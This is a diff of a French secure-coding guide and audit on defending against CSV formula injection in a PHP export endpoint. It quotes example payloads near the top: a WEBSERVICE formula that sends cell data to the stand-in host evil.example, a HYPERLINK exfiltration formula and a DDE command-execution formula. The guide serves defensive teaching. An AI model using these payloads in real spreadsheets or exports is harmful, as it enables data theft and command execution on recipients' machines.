@@ -17,7 +17,7 @@ Stockez ceci comme un « nom d'affichage » parfaitement valide, puis exportez l
 ```
 
 - `=...HYPERLINK...` — exfiltre les cellules voisines vers une URL contrôlée par l'attaquant au clic.
-- `=WEBSERVICE("https://evil.example/?"&A1)` — exfiltre **sans aucun clic** dans les anciens Excel.
+- `=WEBSERVICE("https://evil.example/?"&A1)` — exfiltre **sans aucun clic** dans les anciennes versions d'Excel.
 - `=cmd|'/c calc'!A0` — DDE ; peut exécuter une commande locale après une boîte de dialogue de confirmation.
 
 Rien de tout cela ne touche votre serveur. Votre validation est passée, votre SQL était paramétré — et vous avez quand même livré un exploit fonctionnel à l'intérieur d'un CSV « valide ».
@@ -49,7 +49,7 @@ function neutralizeCsvCell(string $value): string
 }
 ```
 
-La garde `!is_numeric()` est la partie que la plupart des implémentations ratent : préfixer aveuglément chaque `-`/`+` transforme le nombre légitime `-50` en texte `'-50`, cassant les sommes dans la feuille du destinataire. Les nombres passent ; seules les chaînes en forme de formule sont préfixées d'une apostrophe.
+La garde `!is_numeric()` est la partie que la plupart des implémentations ratent : préfixer aveuglément chaque `-`/`+` transforme le nombre légitime `-50` en texte `'-50`, ce qui fausse les sommes dans la feuille du destinataire. Les nombres passent ; seules les chaînes en forme de formule sont préfixées d'une apostrophe.
 
 ---
 
@@ -84,7 +84,7 @@ he said "hi"               → "he said ""hi"""
 
 ## 4. La retourner comme réponse de téléchargement
 
-Construisez la réponse PSR-7 dans le handler. Deux détails supplémentaires au niveau des en-têtes comptent :
+Construisez la réponse PSR-7 dans le handler. Trois autres détails comptent :
 
 ```php
 $filename = 'export-' . date('Ymd') . '.csv';
@@ -97,7 +97,7 @@ return $responseFactory->createResponse(200)
     ->withBody($streamFactory->createStream("\u{FEFF}" . $csv));
 ```
 
-- **`Content-Disposition: attachment`** force un téléchargement au lieu de laisser le navigateur rendre les octets (défense contre le content sniffing).
+- **`Content-Disposition: attachment`** force un téléchargement au lieu de laisser le navigateur afficher les octets (défense contre le content sniffing).
 - **assainissement du `filename`** — n'interpolez jamais un nom contrôlé par l'utilisateur sans supprimer `\r`, `\n` et `"` ; sinon il devient un vecteur d'injection d'en-tête.
 - **BOM (`\u{FEFF}`)** — optionnel ; permet à Excel d'ouvrir correctement l'UTF-8. Cela n'affecte pas la défense contre l'injection.
 
@@ -110,7 +110,7 @@ Gardez la neutralisation dans la couche d'export (un petit value object `CsvWrit
 ### V-01 — Injection de formule via `=` initial ✅ SAFE
 
 **Risque** : Une valeur stockée comme `=1+1` ou `=HYPERLINK(...)` s'exécute à l'ouverture du CSV.
-**Constat** : SAFE — `neutralizeCsvCell()` préfixe `'`, donc la cellule est rendue comme du texte (`'=1+1`).
+**Constat** : SAFE — `neutralizeCsvCell()` ajoute le préfixe `'`, donc la cellule est rendue comme du texte (`'=1+1`).
 
 ---
 
@@ -131,7 +131,7 @@ Gardez la neutralisation dans la couche d'export (un petit value object `CsvWrit
 ### V-04 — Déclencheurs `+`, `-`, `@` en tête ✅ SAFE
 
 **Risque** : Excel évalue aussi les cellules commençant par `+`, `-` et `@`.
-**Constat** : SAFE — tous les quatre sont dans l'ensemble `$dangerous` ; `+budget` → `'+budget`, `@home` → `'@home`.
+**Constat** : SAFE — tous les trois sont dans l'ensemble `$dangerous` ; `+budget` → `'+budget`, `@home` → `'@home`.
 
 ---
 
@@ -158,7 +158,7 @@ Gardez la neutralisation dans la couche d'export (un petit value object `CsvWrit
 
 ### V-08 — Content sniffing / rendu inline ✅ SAFE
 
-**Risque** : Sans `attachment`, un navigateur peut rendre le CSV comme du HTML et exécuter le markup intégré.
+**Risque** : Sans `attachment`, un navigateur peut interpréter le CSV comme du HTML et exécuter le balisage intégré.
 **Constat** : SAFE — `Content-Type: text/csv` + `Content-Disposition: attachment` forcent un téléchargement.
 
 ---
@@ -173,7 +173,7 @@ Gardez la neutralisation dans la couche d'export (un petit value object `CsvWrit
 ### V-10 — Centralisation de la défense ✅ SAFE
 
 **Risque** : La construction CSV ad hoc par handler laisse un endpoint oublier la neutralisation.
-**Constat** : SAFE (par conception) — la neutralisation vit dans une couche d'export unique appliquée via `array_map`, donc chaque colonne de chaque export est couverte.
+**Constat** : SAFE (par conception) — la neutralisation est réalisée dans une couche d'export unique appliquée via `array_map`, donc chaque colonne de chaque export est couverte.
 
 ---
 
@@ -192,12 +192,12 @@ Gardez la neutralisation dans la couche d'export (un petit value object `CsvWrit
 | V-09 | Corruption des nombres négatifs | ✅ SAFE |
 | V-10 | Centralisation de la défense | ✅ SAFE |
 
-**10 SAFE, 0 EXPOSED.** Aucun constat critique. La règle de neutralisation du caractère initial (avec une garde numérique) plus le quoting RFC 4180 et une réponse de téléchargement `attachment` ferment la surface d'injection CSV. La seule réserve résiduelle est humaine : l'apostrophe `'` de neutralisation est visible comme une apostrophe initiale dans certains parseurs CSV non-tableur — acceptable, puisque l'alternative est l'exécution de code dans le tableur du destinataire.
+**10 SAFE, 0 EXPOSED.** Aucun constat critique. La règle de neutralisation du caractère initial (avec une garde numérique) plus le quoting RFC 4180 et une réponse de téléchargement `attachment` éliminent la surface d'injection CSV. La seule réserve résiduelle est d'ordre cosmétique : l'apostrophe `'` de neutralisation est visible comme une apostrophe initiale dans certains parseurs CSV non-tableur — acceptable, puisque l'alternative est l'exécution de code dans le tableur du destinataire.
 
 ---
 
 ## Guides associés
 
-- [CSV bulk import](csv-bulk-import.md) — le côté entrée (succès partiel, détection des doublons)
-- [Data export API](data-export-api.md) — flux d'export asynchrone protégé par token
-- [SQL injection defense](sql-injection.md) — la classe d'injection côté requête
+- [Import CSV en masse](csv-bulk-import.md) — le côté entrée (succès partiel, détection des doublons)
+- [API d'export de données](data-export-api.md) — flux d'export asynchrone protégé par token
+- [Défense contre l'injection SQL](sql-injection.md) — la classe d'injection côté requête
